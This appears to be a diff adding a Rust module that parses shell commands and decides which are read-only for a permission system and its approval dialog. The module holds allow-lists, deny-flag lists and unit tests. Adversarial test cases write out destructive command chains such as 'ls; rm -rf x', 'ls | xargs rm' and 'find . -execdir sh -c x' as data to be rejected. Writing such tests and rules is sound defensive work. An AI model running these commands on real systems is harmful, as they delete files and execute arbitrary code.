@@ -1,0 +1,1001 @@
+//! A conservative reader for shell commands, used by permissions and by the
+//! permission dialog.
+//!
+//! [`parse`] splits a command into simple commands ("segments") joined by
+//! `&&`, `||`, `;`, `|`, `|&`, `&`, or newlines, with quotes and escapes
+//! resolved and redirections pulled out. Anything it cannot reason about
+//! (command or process substitution, subshells, brace groups, here-docs,
+//! unbalanced quotes) makes it return `None`, and callers treat the command
+//! as opaque.
+//!
+//! [`is_read_only`] classifies a command from a data table of read-only
+//! programs and subcommands; a command is read-only only when every segment
+//! is, no segment writes a file through a redirection, and no segment sets
+//! environment variables.
+
+use std::path::Path;
+
+/// One simple command of a list or pipeline.
+#[derive(Clone, Debug, PartialEq, Eq)]
+pub struct Segment {
+    /// The segment's source text, trimmed (redirections included).
+    pub raw: String,
+    /// Byte range of `raw` in the parsed command.
+    pub start: usize,
+    pub end: usize,
+    /// Words with quotes and escapes removed, redirections and leading
+    /// `NAME=value` assignments left out.
+    pub words: Vec<String>,
+    /// Leading `NAME=value` assignments.
+    pub assignments: Vec<String>,
+    /// Redirections: `(operator, target)`, e.g. `(">", "out.txt")`,
+    /// `("2>&", "1")`.
+    pub redirects: Vec<(String, String)>,
+    /// The operator that ends this segment (`&&`, `|`, `;`, `\n`, …), empty
+    /// for the last one.
+    pub op: String,
+}
+
+impl Segment {
+    /// True when a redirection writes or truncates a file. `/dev/null`,
+    /// duplicating descriptors (`2>&1`, `>&2`), and closing them do not
+    /// count.
+    pub fn writes_file(&self) -> bool {
+        self.redirects.iter().any(|(op, target)| {
+            let op_core = op.trim_start_matches(|c: char| c.is_ascii_digit());
+            let output = matches!(op_core, ">" | ">>" | ">|" | "&>" | "&>>" | "<>" | ">&");
+            if !output {
+                return false;
+            }
+            if op_core == ">&" && (target == "-" || target.chars().all(|c| c.is_ascii_digit())) {
+                return false;
+            }
+            target != "/dev/null"
+        })
+    }
+
+    /// The words joined by single spaces: `git  log -n 5` → `git log -n 5`.
+    pub fn normalized(&self) -> String {
+        self.words.join(" ")
+    }
+}
+
+/// Split `command` into segments, or `None` when it uses constructs this
+/// reader does not follow.
+pub fn parse(command: &str) -> Option<Vec<Segment>> {
+    Parser { src: command, chars: command.char_indices().collect(), pos: 0, first_only: false }.run()
+}
+
+/// The first segment of `command` and the byte offset where the rest
+/// starts, read even when later parts use constructs [`parse`] refuses
+/// (a here-doc after `cd x &&`). `None` when the command is one segment.
+fn leading_segment(command: &str) -> Option<(Segment, usize)> {
+    let mut parser = Parser { src: command, chars: command.char_indices().collect(), pos: 0, first_only: true };
+    let mut segments = parser.clone_run()?;
+    if segments.len() != 1 || segments[0].op.is_empty() {
+        return None;
+    }
+    let rest = parser.offset();
+    Some((segments.remove(0), rest))
+}
+
+struct Parser<'a> {
+    src: &'a str,
+    chars: Vec<(usize, char)>,
+    pos: usize,
+    /// Stop after the first segment's operator.
+    first_only: bool,
+}
+
+impl Parser<'_> {
+    fn peek(&self, ahead: usize) -> Option<char> {
+        self.chars.get(self.pos + ahead).map(|(_, c)| *c)
+    }
+
+    fn offset(&self) -> usize {
+        self.chars.get(self.pos).map(|(i, _)| *i).unwrap_or(self.src.len())
+    }
+
+    fn run(mut self) -> Option<Vec<Segment>> {
+        self.clone_run()
+    }
+
+    fn clone_run(&mut self) -> Option<Vec<Segment>> {
+        let mut segments = Vec::new();
+        let mut seg = SegBuilder::new(0);
+        loop {
+            self.skip_blanks();
+            let Some(c) = self.peek(0) else { break };
+            // Operators that end a segment.
+            let op: Option<&str> = match (c, self.peek(1)) {
+                ('&', Some('&')) => Some("&&"),
+                ('|', Some('|')) => Some("||"),
+                ('|', Some('&')) => Some("|&"),
+                (';', Some(';')) => return None, // `case` arms
+                ('&', Some('>')) => None,
+                ('&', _) => Some("&"),
+                ('|', _) => Some("|"),
+                (';', _) => Some(";"),
+                ('\n', _) => Some("\n"),
+                _ => None,
+            };
+            if let Some(op) = op {
+                let end = self.offset();
+                self.pos += op.chars().count();
+                seg.finish(self.src, end, op, &mut segments);
+                if self.first_only && !segments.is_empty() {
+                    self.skip_blanks();
+                    return Some(segments);
+                }
+                seg = SegBuilder::new(self.offset());
+                continue;
+            }
+            match c {
+                '#' => {
+                    // A comment runs to the end of the line.
+                    while self.peek(0).is_some_and(|c| c != '\n') {
+                        self.pos += 1;
+                    }
+                }
+                '(' | ')' => return None,
+                _ => {
+                    if let Some(redirect) = self.redirect()? {
+                        seg.redirects.push(redirect);
+                        continue;
+                    }
+                    let word = self.word()?;
+                    if seg.words.is_empty() && is_assignment(&word.0) && !word.1 {
+                        seg.assignments.push(word.0);
+                    } else {
+                        // `{ …; }` groups and keywords are not followed.
+                        if !word.1 && seg.words.is_empty() && matches!(word.0.as_str(), "{" | "}") {
+                            return None;
+                        }
+                        seg.words.push(word.0);
+                    }
+                }
+            }
+        }
+        let end = self.src.len();
+        seg.finish(self.src, end, "", &mut segments);
+        Some(segments)
+    }
+
+    fn skip_blanks(&mut self) {
+        while let Some(c) = self.peek(0) {
+            if c == ' ' || c == '\t' || c == '\r' {
+                self.pos += 1;
+            } else if c == '\\' && self.peek(1) == Some('\n') {
+                self.pos += 2;
+            } else {
+                break;
+            }
+        }
+    }
+
+    /// A redirection at the cursor: `>`, `2>>`, `&>`, `<`, `2>&1`, …
+    /// `Some(None)` when there is none; `None` for here-docs and process
+    /// substitution.
+    fn redirect(&mut self) -> Option<Option<(String, String)>> {
+        let start = self.pos;
+        let mut op = String::new();
+        while let Some(c) = self.peek(0).filter(|c| c.is_ascii_digit()) {
+            op.push(c);
+            self.pos += 1;
+        }
+        let c = self.peek(0);
+        if !matches!(c, Some('<' | '>')) && !(c == Some('&') && self.peek(1) == Some('>') && op.is_empty()) {
+            self.pos = start;
+            return Some(None);
+        }
+        if c == Some('&') {
+            op.push('&');
+            self.pos += 1;
+        }
+        let first = self.peek(0)?;
+        op.push(first);
+        self.pos += 1;
+        match (first, self.peek(0)) {
+            ('<', Some('<')) => return None, // here-doc / here-string
+            ('<' | '>', Some('(')) => return None, // process substitution
+            ('>', Some('>' | '|')) | ('<', Some('>')) => {
+                op.push(self.peek(0)?);
+                self.pos += 1;
+            }
+            (_, Some('&')) => {
+                op.push('&');
+                self.pos += 1;
+            }
+            _ => {}
+        }
+        self.skip_blanks();
+        if matches!(self.peek(0), None | Some('\n' | ';' | '&' | '|')) {
+            return None;
+        }
+        let (target, _) = self.word()?;
+        Some(Some((op, target)))
+    }
+
+    /// One word with quotes and escapes resolved, and whether any part of
+    /// it was quoted. `None` on substitutions or an unterminated quote.
+    fn word(&mut self) -> Option<(String, bool)> {
+        let mut out = String::new();
+        let mut quoted = false;
+        while let Some(c) = self.peek(0) {
+            match c {
+                ' ' | '\t' | '\r' | '\n' | ';' | '|' | '<' | '>' => break,
+                '&' => break,
+                '(' | ')' => {
+                    // `name()` function definitions and `@(…)` globs.
+                    return None;
+                }
+                '`' => return None,
+                '$' => {
+                    if self.peek(1) == Some('(') {
+                        return None;
+                    }
+                    out.push(c);
+                    self.pos += 1;
+                }
+                '\\' => {
+                    match self.peek(1) {
+                        Some('\n') => {}
+                        Some(next) => out.push(next),
+                        None => {}
+                    }
+                    self.pos += 2;
+                }
+                '\'' => {
+                    quoted = true;
+                    self.pos += 1;
+                    loop {
+                        let c = self.peek(0)?;
+                        self.pos += 1;
+                        if c == '\'' {
+                            break;
+                        }
+                        out.push(c);
+                    }
+                }
+                '"' => {
+                    quoted = true;
+                    self.pos += 1;
+                    loop {
+                        let c = self.peek(0)?;
+                        self.pos += 1;
+                        match c {
+                            '"' => break,
+                            '`' => return None,
+                            '$' if self.peek(0) == Some('(') => return None,
+                            '\\' => {
+                                let next = self.peek(0)?;
+                                self.pos += 1;
+                                match next {
+                                    '"' | '\\' | '$' | '`' => out.push(next),
+                                    '\n' => {}
+                                    other => {
+                                        out.push('\\');
+                                        out.push(other);
+                                    }
+                                }
+                            }
+                            other => out.push(other),
+                        }
+                    }
+                }
+                other => {
+                    out.push(other);
+                    self.pos += 1;
+                }
+            }
+        }
+        Some((out, quoted))
+    }
+}
+
+struct SegBuilder {
+    start: usize,
+    words: Vec<String>,
+    assignments: Vec<String>,
+    redirects: Vec<(String, String)>,
+}
+
+impl SegBuilder {
+    fn new(start: usize) -> Self {
+        Self { start, words: Vec::new(), assignments: Vec::new(), redirects: Vec::new() }
+    }
+
+    fn finish(self, src: &str, end: usize, op: &str, out: &mut Vec<Segment>) {
+        let slice = &src[self.start..end];
+        let lead = slice.len() - slice.trim_start().len();
+        let raw = slice.trim().to_string();
+        if self.words.is_empty() && self.assignments.is_empty() && self.redirects.is_empty() {
+            // `a && \n b` or a trailing `;`: keep the operator on the previous segment.
+            if let Some(last) = out.last_mut() {
+                if last.op.is_empty() || last.op == "\n" || last.op == ";" {
+                    last.op = op.to_string();
+                }
+            }
+            return;
+        }
+        let start = self.start + lead;
+        out.push(Segment {
+            end: start + raw.len(),
+            start,
+            raw,
+            words: self.words,
+            assignments: self.assignments,
+            redirects: self.redirects,
+            op: op.to_string(),
+        });
+    }
+}
+
+fn is_assignment(word: &str) -> bool {
+    let Some((name, _)) = word.split_once('=') else { return false };
+    let mut chars = name.chars();
+    chars.next().is_some_and(|c| c.is_ascii_alphabetic() || c == '_')
+        && chars.all(|c| c.is_ascii_alphanumeric() || c == '_')
+}
+
+// ── Read-only classification ────────────────────────────────────────────────
+
+/// How a program's arguments decide whether a call is read-only.
+enum Check {
+    /// Any arguments.
+    Any,
+    /// Any arguments except these options. `--long` entries also match
+    /// `--long=value`; one-letter `-x` entries also match inside clusters
+    /// (`-ux`) and with attached values (`-xfile`); longer single-dash
+    /// entries (`-exec`) match exactly.
+    DenyFlags(&'static [&'static str]),
+    /// The first non-option argument must be one of these subcommands
+    /// (`npm ls`); a `sub verb` entry also checks the next word
+    /// (`config get`).
+    Subcommands(&'static [&'static str]),
+    /// At most this many non-option arguments (`uniq in out` writes `out`).
+    MaxOperands(usize),
+    /// No arguments at all (`hostname name` renames the host).
+    Bare,
+    Custom(fn(&[String]) -> bool),
+}
+
+/// Programs that only read. Commands not listed here, or listed but called
+/// with a writing option, ask for approval.
+const READ_ONLY: &[(&str, Check)] = &[
+    // Navigation and listing.
+    ("cd", Check::Any),
+    ("pwd", Check::Any),
+    ("ls", Check::Any),
+    ("exa", Check::Any),
+    ("eza", Check::Any),
+    ("tree", Check::DenyFlags(&["-o"])),
+    ("du", Check::Any),
+    ("df", Check::Any),
+    ("stat", Check::Any),
+    ("file", Check::Any),
+    ("realpath", Check::Any),
+    ("readlink", Check::Any),
+    ("basename", Check::Any),
+    ("dirname", Check::Any),
+    ("which", Check::Any),
+    ("whereis", Check::Any),
+    ("type", Check::Any),
+    ("command", Check::Custom(command_lookup)),
+    // Reading and filtering text.
+    ("cat", Check::Any),
+    ("bat", Check::Any),
+    ("head", Check::Any),
+    ("tail", Check::Any),
+    ("wc", Check::Any),
+    ("nl", Check::Any),
+    ("tac", Check::Any),
+    ("rev", Check::Any),
+    ("cut", Check::Any),
+    ("tr", Check::Any),
+    ("fold", Check::Any),
+    ("fmt", Check::Any),
+    ("paste", Check::Any),
+    ("join", Check::Any),
+    ("column", Check::Any),
+    ("expand", Check::Any),
+    ("unexpand", Check::Any),
+    ("comm", Check::Any),
+    ("cmp", Check::Any),
+    ("diff", Check::Any),
+    ("od", Check::Any),
+    ("hexdump", Check::Any),
+    ("strings", Check::Any),
+    ("md5sum", Check::Any),
+    ("sha1sum", Check::Any),
+    ("sha256sum", Check::Any),
+    ("sha512sum", Check::Any),
+    ("b2sum", Check::Any),
+    ("cksum", Check::Any),
+    ("sort", Check::DenyFlags(&["-o", "--output", "--compress-program"])),
+    ("uniq", Check::MaxOperands(1)),
+    ("sed", Check::Custom(sed_read_only)),
+    ("jq", Check::Any),
+    ("yq", Check::DenyFlags(&["-i", "--inplace"])),
+    ("echo", Check::Any),
+    ("printf", Check::Any),
+    ("seq", Check::Any),
+    ("true", Check::Any),
+    ("false", Check::Any),
+    ("test", Check::Any),
+    ("[", Check::Any),
+    ("sleep", Check::Any),
+    // Searching.
+    ("grep", Check::Any),
+    ("egrep", Check::Any),
+    ("fgrep", Check::Any),
+    ("rg", Check::DenyFlags(&["--pre"])),
+    ("ag", Check::Any),
+    ("ack", Check::Any),
+    (
+        "find",
+        Check::DenyFlags(&["-exec", "-execdir", "-ok", "-okdir", "-delete", "-fprint", "-fprint0", "-fprintf", "-fls"]),
+    ),
+    ("fd", Check::DenyFlags(&["-x", "--exec", "-X", "--exec-batch"])),
+    ("fdfind", Check::DenyFlags(&["-x", "--exec", "-X", "--exec-batch"])),
+    ("locate", Check::Any),
+    // System state.
+    ("date", Check::DenyFlags(&["-s", "--set"])),
+    ("uname", Check::Any),
+    ("whoami", Check::Any),
+    ("id", Check::Any),
+    ("groups", Check::Any),
+    ("hostname", Check::Bare),
+    ("uptime", Check::Any),
+    ("nproc", Check::Any),
+    ("free", Check::Any),
+    ("ps", Check::Any),
+    // Tools with read-only subcommands.
+    ("git", Check::Custom(git_read_only)),
+    ("cargo", Check::Subcommands(&["metadata", "tree", "pkgid", "locate-project", "version", "verify-project"])),
+    ("npm", Check::Subcommands(&["ls", "list", "ll", "la", "view", "info", "show", "outdated", "why", "explain", "root", "prefix", "config get", "config list", "help"])),
+    ("pnpm", Check::Subcommands(&["ls", "list", "outdated", "why", "root", "config get", "config list"])),
+    ("yarn", Check::Subcommands(&["list", "info", "why", "outdated", "config get", "config list"])),
+    ("pip", Check::Subcommands(&["list", "show", "freeze", "check"])),
+    ("pip3", Check::Subcommands(&["list", "show", "freeze", "check"])),
+    ("go", Check::Subcommands(&["version", "list", "doc", "env"])),
+    ("rustc", Check::Subcommands(&[])),
+    ("docker", Check::Subcommands(&["ps", "images", "inspect", "logs", "version", "info"])),
+    ("kubectl", Check::Subcommands(&["get", "describe", "logs", "version", "explain", "top", "config view", "config get-contexts", "config current-context"])),
+    ("gh", Check::Subcommands(&["pr view", "pr list", "pr status", "pr diff", "pr checks", "issue view", "issue list", "issue status", "repo view", "run list", "run view", "release list", "release view"])),
+];
+
+/// Options that change what a listed subcommand does into a write.
+const SUBCOMMAND_DENY: &[(&str, &str, &[&str])] = &[
+    ("go", "env", &["-w", "-u"]),
+];
+
+/// True when every part of `command` only reads. Unknown programs,
+/// file redirections, substitutions, subshells, and variable assignments
+/// all make it false.
+pub fn is_read_only(command: &str) -> bool {
+    if command.trim().is_empty() {
+        return true;
+    }
+    match parse(command) {
+        Some(segments) => !segments.is_empty() && segments.iter().all(segment_read_only),
+        None => false,
+    }
+}
+
+/// One segment of a parsed command only reads.
+pub fn segment_read_only(segment: &Segment) -> bool {
+    segment.assignments.is_empty() && !segment.writes_file() && words_read_only(&segment.words)
+}
+
+fn words_read_only(words: &[String]) -> bool {
+    let Some(program) = words.first() else {
+        // A bare redirection (`< file`) reads; `> file` was caught above.
+        return true;
+    };
+    // `./ls` or `/tmp/x/git` may be anything.
+    if program.contains('/') || program.is_empty() {
+        return false;
+    }
+    let args = &words[1..];
+    // `<tool> --version` / `--help` only prints.
+    if args.len() == 1 && matches!(args[0].as_str(), "--version" | "--help") && is_plain_program(program) {
+        return true;
+    }
+    let Some((_, check)) = READ_ONLY.iter().find(|(name, _)| name == program) else {
+        return false;
+    };
+    match check {
+        Check::Any => true,
+        Check::Bare => args.is_empty(),
+        Check::DenyFlags(denied) => !args.iter().any(|a| flag_denied(a, denied)),
+        Check::MaxOperands(n) => args.iter().filter(|a| !a.starts_with('-')).count() <= *n,
+        Check::Subcommands(subs) => {
+            let operands: Vec<&str> = args.iter().map(String::as_str).filter(|a| !a.starts_with('-')).collect();
+            let Some(first) = operands.first() else { return false };
+            let allowed = subs.iter().any(|sub| {
+                let mut parts = sub.split(' ');
+                let head = parts.next().unwrap_or("");
+                match parts.next() {
+                    Some(verb) => head == *first && operands.get(1) == Some(&verb),
+                    None => head == *first,
+                }
+            });
+            allowed
+                && !SUBCOMMAND_DENY.iter().any(|(prog, sub, flags)| {
+                    prog == program && sub == first && args.iter().any(|a| flag_denied(a, flags))
+                })
+        }
+        Check::Custom(check) => check(args),
+    }
+}
+
+fn is_plain_program(program: &str) -> bool {
+    program.chars().all(|c| c.is_ascii_alphanumeric() || matches!(c, '-' | '_' | '.' | '+'))
+}
+
+fn flag_denied(arg: &str, denied: &[&str]) -> bool {
+    denied.iter().any(|flag| {
+        if flag.starts_with("--") {
+            arg == *flag || arg.starts_with(&format!("{flag}="))
+        } else if flag.len() == 2 {
+            let letter = flag.chars().nth(1).unwrap_or(' ');
+            arg.starts_with('-') && !arg.starts_with("--") && arg[1..].chars().take_while(|c| c.is_ascii_alphabetic()).any(|c| c == letter)
+        } else {
+            arg == *flag
+        }
+    })
+}
+
+/// `command -v name` only looks the name up; `command name` runs it.
+fn command_lookup(args: &[String]) -> bool {
+    matches!(args.first().map(String::as_str), Some("-v" | "-V"))
+}
+
+/// `sed` that only prints: no in-place editing, no script files, and every
+/// script command one of `p`, `d`, `q`, `=`, `n`, `l`, or `s///` with
+/// printing flags (no `w` file or `e` execute anywhere).
+fn sed_read_only(args: &[String]) -> bool {
+    let mut scripts: Vec<&str> = Vec::new();
+    let mut saw_script_flag = false;
+    let mut iter = args.iter().peekable();
+    while let Some(arg) = iter.next() {
+        let a = arg.as_str();
+        if a == "-i" || a.starts_with("--in-place") || a.starts_with("-f") || a == "--file" || a.starts_with("--file=") {
+            return false;
+        }
+        if a.starts_with('-') && !a.starts_with("--") && a[1..].contains('i') {
+            return false;
+        }
+        if a == "-e" || a == "--expression" {
+            saw_script_flag = true;
+            match iter.next() {
+                Some(script) => scripts.push(script),
+                None => return false,
+            }
+        } else if let Some(script) = a.strip_prefix("--expression=") {
+            saw_script_flag = true;
+            scripts.push(script);
+        } else if a.starts_with('-') {
+            continue;
+        } else if !saw_script_flag && scripts.is_empty() {
+            scripts.push(a);
+        }
+    }
+    !scripts.is_empty() && scripts.iter().all(|s| sed_script_prints_only(s))
+}
+
+fn sed_script_prints_only(script: &str) -> bool {
+    let chars: Vec<char> = script.chars().collect();
+    let mut i = 0;
+    let skip_ws = |i: &mut usize| {
+        while *i < chars.len() && (chars[*i].is_whitespace() || chars[*i] == ';') {
+            *i += 1;
+        }
+    };
+    let regex_end = |start: usize, delim: char| -> Option<usize> {
+        let mut j = start;
+        while j < chars.len() {
+            if chars[j] == '\\' {
+                j += 2;
+                continue;
+            }
+            if chars[j] == delim {
+                return Some(j);
+            }
+            j += 1;
+        }
+        None
+    };
+    skip_ws(&mut i);
+    while i < chars.len() {
+        // Address: numbers, `$`, `/re/`, ranges, `!`.
+        loop {
+            match chars.get(i) {
+                Some(c) if c.is_ascii_digit() || matches!(c, '$' | ',' | '~' | '!' | '+' | ' ') => i += 1,
+                Some('/') => match regex_end(i + 1, '/') {
+                    Some(end) => i = end + 1,
+                    None => return false,
+                },
+                _ => break,
+            }
+        }
+        let Some(&cmd) = chars.get(i) else { return false };
+        i += 1;
+        match cmd {
+            'p' | 'P' | 'd' | 'D' | 'q' | 'Q' | '=' | 'n' | 'N' | 'l' | 'g' | 'G' | 'h' | 'H' | 'x' => {}
+            '{' | '}' => {}
+            's' | 'y' => {
+                let Some(&delim) = chars.get(i) else { return false };
+                if delim.is_alphanumeric() || delim == '\\' || delim == '\n' {
+                    return false;
+                }
+                let Some(mid) = regex_end(i + 1, delim) else { return false };
+                let Some(end) = regex_end(mid + 1, delim) else { return false };
+                i = end + 1;
+                // Flags: g, p, i, I, m, M, digits. `w file` and `e` write/run.
+                while let Some(&f) = chars.get(i) {
+                    if f == 'g' || f == 'p' || f == 'i' || f == 'I' || f == 'm' || f == 'M' || f.is_ascii_digit() {
+                        if cmd == 'y' {
+                            return false;
+                        }
+                        i += 1;
+                    } else {
+                        break;
+                    }
+                }
+            }
+            _ => return false,
+        }
+        while i < chars.len() && chars[i] == ' ' {
+            i += 1;
+        }
+        match chars.get(i) {
+            None => break,
+            Some(';' | '\n' | '}') => skip_ws(&mut i),
+            Some(_) if cmd == '{' => {}
+            Some(_) => return false,
+        }
+    }
+    true
+}
+
+/// `git` reads: inspection subcommands, with the options that would write
+/// (`branch -d`, `config --unset`, `diff --output`, …) excluded.
+fn git_read_only(args: &[String]) -> bool {
+    // Global options before the subcommand.
+    let mut i = 0;
+    while i < args.len() {
+        let a = args[i].as_str();
+        match a {
+            "--no-pager" | "--paginate" | "-P" | "--no-optional-locks" | "--bare" | "--literal-pathspecs" | "--no-replace-objects" => i += 1,
+            "-C" | "--git-dir" | "--work-tree" | "--namespace" => i += 2,
+            _ if a.starts_with("--git-dir=") || a.starts_with("--work-tree=") || a.starts_with("--namespace=") => i += 1,
+            // `-c key=value` can name a program to run (`core.pager`,
+            // `diff.external`); `--exec-path` swaps git's own commands.
+            _ => break,
+        }
+    }
+    let Some(sub) = args.get(i) else { return false };
+    let rest: Vec<&str> = args[i + 1..].iter().map(String::as_str).collect();
+    let has = |flags: &[&str]| rest.iter().any(|a| flag_denied(a, flags));
+    let operands: Vec<&str> = rest.iter().copied().filter(|a| !a.starts_with('-')).collect();
+    match sub.as_str() {
+        "status" | "log" | "show" | "rev-parse" | "ls-files" | "ls-tree" | "cat-file" | "blame" | "annotate"
+        | "describe" | "shortlog" | "grep" | "merge-base" | "count-objects" | "for-each-ref" | "name-rev"
+        | "rev-list" | "whatchanged" | "show-ref" | "check-ignore" | "check-attr" | "ls-remote" | "version"
+        | "help" | "var" | "cherry" | "range-diff" => !has(&["--output", "--ext-diff", "--open-files-in-pager", "-O"]),
+        "diff" | "diff-tree" | "diff-files" | "diff-index" => !has(&["--output", "--ext-diff"]),
+        "branch" => {
+            !has(&[
+                "-d", "-D", "-m", "-M", "-c", "-C", "-f", "-u", "--delete", "--move", "--copy", "--force",
+                "--set-upstream-to", "--unset-upstream", "--edit-description", "--track", "--no-track",
+            ]) && (operands.is_empty() || has(&["--list", "-l", "--contains", "--merged", "--no-merged", "--points-at"]))
+        }
+        "tag" => {
+            !has(&["-d", "--delete", "-a", "-s", "-u", "-f", "--force", "-m", "-F", "--annotate", "--sign"])
+                && (operands.is_empty() || has(&["-l", "--list", "--contains", "--points-at", "--merged", "--no-merged"]))
+        }
+        "config" => {
+            let reading = has(&["--get", "--get-all", "--get-regexp", "--get-urlmatch", "--list", "-l", "--show-origin", "--show-scope"]);
+            let writing = has(&[
+                "--unset", "--unset-all", "--add", "--replace-all", "--rename-section", "--remove-section", "--edit", "-e",
+            ]);
+            // `config get`/`config list` (git ≥ 2.46), or one bare key.
+            let new_style = matches!(operands.first(), Some(&"get" | &"list"));
+            !writing && (reading || new_style || operands.len() <= 1)
+        }
+        "remote" => match operands.first() {
+            None => true,
+            Some(&"show" | &"get-url") => true,
+            _ => false,
+        },
+        "stash" => matches!(operands.first(), Some(&"list" | &"show")),
+        "worktree" => matches!(operands.first(), Some(&"list")),
+        "reflog" => matches!(operands.first(), None | Some(&"show")) && !has(&["--expire"]),
+        "submodule" => matches!(operands.first(), None | Some(&"status" | &"summary")),
+        "notes" => matches!(operands.first(), None | Some(&"list" | &"show")),
+        _ => false,
+    }
+}
+
+// ── Display ─────────────────────────────────────────────────────────────────
+
+/// `command` without a leading `cd <cwd> &&` (or `;`): changing into the
+/// directory the command already runs in does nothing. Any quoting and
+/// trailing slash are accepted; other directories are kept.
+pub fn strip_cd_cwd<'a>(command: &'a str, cwd: &Path) -> &'a str {
+    let mut rest = command;
+    // `cd /x && cd /x && …` happens too.
+    for _ in 0..4 {
+        let Some((first, next)) = leading_segment(rest) else { return rest };
+        let is_cd = first.words.len() == 2
+            && first.words[0] == "cd"
+            && first.redirects.is_empty()
+            && first.assignments.is_empty()
+            && matches!(first.op.as_str(), "&&" | ";" | "\n")
+            && same_dir(&first.words[1], cwd);
+        if !is_cd || rest[next..].trim().is_empty() {
+            return rest;
+        }
+        rest = rest[next..].trim_start();
+    }
+    rest
+}
+
+fn same_dir(raw: &str, cwd: &Path) -> bool {
+    if raw.is_empty() || raw == "-" {
+        return false;
+    }
+    let path = crate::config::resolve_user_path(raw, cwd);
+    let a = crate::config::normalize_path(&path);
+    let b = crate::config::normalize_path(cwd);
+    if a == b {
+        return true;
+    }
+    match (std::fs::canonicalize(&a), std::fs::canonicalize(&b)) {
+        (Ok(x), Ok(y)) => x == y,
+        _ => false,
+    }
+}
+
+/// Absolute paths under `cwd` written relative (`/repo/src/a.rs` →
+/// `src/a.rs`, `/repo` → `.`) wherever they appear as a whole path in
+/// `text`, quoted or not.
+pub fn relativize_paths(text: &str, cwd: &Path) -> String {
+    let root = cwd.to_string_lossy().trim_end_matches('/').to_string();
+    if root.len() < 2 {
+        return text.to_string();
+    }
+    let boundary_before = |c: Option<char>| {
+        c.is_none_or(|c| c.is_whitespace() || matches!(c, '"' | '\'' | '=' | ':' | '(' | '[' | '{' | ',' | '<' | '>' | '|' | ';' | '&' | '`'))
+    };
+    let boundary_after = |c: Option<char>| {
+        c.is_none_or(|c| c.is_whitespace() || matches!(c, '"' | '\'' | ':' | ')' | ']' | '}' | ',' | ';' | '&' | '|' | '<' | '>' | '`'))
+    };
+    let mut out = String::with_capacity(text.len());
+    let mut i = 0;
+    while let Some(found) = text[i..].find(&root) {
+        let at = i + found;
+        let before = text[..at].chars().next_back();
+        let after_index = at + root.len();
+        let after = text[after_index..].chars().next();
+        out.push_str(&text[i..at]);
+        if boundary_before(before) {
+            if after == Some('/') {
+                // `/repo/` alone is the directory itself.
+                let tail = &text[after_index + 1..];
+                if boundary_after(tail.chars().next()) {
+                    out.push('.');
+                }
+                i = after_index + 1;
+                continue;
+            }
+            if boundary_after(after) {
+                out.push('.');
+                i = after_index;
+                continue;
+            }
+        }
+        out.push_str(&root);
+        i = after_index;
+    }
+    out.push_str(&text[i..]);
+    out
+}
+
+/// What a permission dialog shows for a Bash command: verbatim, minus a
+/// leading `cd <cwd> &&`, with paths under `cwd` relative.
+pub fn display_command(command: &str, cwd: &Path) -> String {
+    relativize_paths(strip_cd_cwd(command.trim_end(), cwd), cwd)
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+    use std::path::PathBuf;
+
+    fn words(cmd: &str) -> Vec<Vec<String>> {
+        parse(cmd).unwrap().into_iter().map(|s| s.words).collect()
+    }
+
+    #[test]
+    fn parses_lists_pipes_and_quotes() {
+        assert_eq!(words("ls -la && git status"), vec![vec!["ls", "-la"], vec!["git", "status"]]);
+        assert_eq!(words("echo 'a b' \"c d\" e\\ f"), vec![vec!["echo", "a b", "c d", "e f"]]);
+        assert_eq!(words("a | b || c; d & e |& f"), vec![vec!["a"], vec!["b"], vec!["c"], vec!["d"], vec!["e"], vec!["f"]]);
+        assert_eq!(words("echo 'x && y' ; ls"), vec![vec!["echo", "x && y"], vec!["ls"]]);
+        assert_eq!(words("ls # rm -rf x"), vec![vec!["ls"]]);
+        assert_eq!(words("ls \\\n  -la"), vec![vec!["ls", "-la"]]);
+        let seg = &parse("cargo test 2>&1 >/dev/null").unwrap()[0];
+        assert_eq!(seg.words, vec!["cargo", "test"]);
+        assert_eq!(seg.redirects, vec![("2>&".to_string(), "1".to_string()), (">".to_string(), "/dev/null".to_string())]);
+        assert!(!seg.writes_file());
+        let seg = &parse("FOO=1 make").unwrap()[0];
+        assert_eq!(seg.assignments, vec!["FOO=1"]);
+        assert_eq!(seg.words, vec!["make"]);
+    }
+
+    #[test]
+    fn refuses_what_it_cannot_follow() {
+        for cmd in [
+            "cat $(rm x)",
+            "echo `rm x`",
+            "echo \"$(rm x)\"",
+            "(rm x)",
+            "{ rm x; }",
+            "cat <<EOF\nhi\nEOF",
+            "diff <(ls a) <(ls b)",
+            "echo 'unterminated",
+            "f() { rm x; }",
+            "echo $((1+2))",
+            "case x in a) ;; esac",
+        ] {
+            assert!(parse(cmd).is_none(), "{cmd}");
+        }
+        // `$(` inside single quotes is text.
+        assert!(parse("echo '$(rm x)'").is_some());
+    }
+
+    #[test]
+    fn read_only_commands_and_chains() {
+        for cmd in [
+            "ls",
+            "pwd && ls -la",
+            "git status",
+            "git log --oneline -20 2>&1 | head -30",
+            "pwd && ls -la && git status 2>&1 | head -50",
+            "git --no-pager diff HEAD~1 -- src/",
+            "git -C /some/repo log -n 5",
+            "git config user.name",
+            "git config --get user.email",
+            "git branch -a",
+            "git branch --show-current",
+            "git remote -v",
+            "git stash list",
+            "git tag",
+            "cat a.txt | grep foo | wc -l",
+            "rg -n 'fn main' src/",
+            "find . -name '*.rs' -type f",
+            "echo hi >/dev/null 2>&1",
+            "echo '=== x ===' && wc -l todo/cli.py",
+            "head -n 20 < file.txt",
+            "sed -n '1,20p' file",
+            "sed -n '/start/,/end/p' f",
+            "sed 's/a/b/g' f",
+            "sort -u names.txt",
+            "uniq -c",
+            "which python3; python3 --version",
+            "cd src && ls",
+            "npm ls --depth=0",
+            "cargo metadata --format-version 1",
+            "command -v cargo",
+            "ls -la # list",
+            "",
+        ] {
+            assert!(is_read_only(cmd), "should be read-only: {cmd}");
+        }
+    }
+
+    #[test]
+    fn adversarial_commands_are_not_read_only() {
+        for cmd in [
+            "ls; rm -rf x",
+            "ls && rm -rf x",
+            "ls || rm x",
+            "ls | xargs rm",
+            "cat $(rm x)",
+            "cat `rm x`",
+            "echo > file",
+            "echo hi >> file",
+            "echo hi 2> err.log",
+            "echo hi &> out",
+            "echo hi >| out",
+            "ls >&out.txt",
+            "cat <> file",
+            "find . -delete",
+            "find . -name x -exec rm {} \\;",
+            "find . -execdir sh -c x \\;",
+            "find . -fprint out",
+            "fd x -x rm",
+            "rg --pre ./evil x",
+            "rg --pre=./evil x",
+            "sort -o out in",
+            "sort -uo out in",
+            "uniq in out",
+            "sed -i 's/a/b/' f",
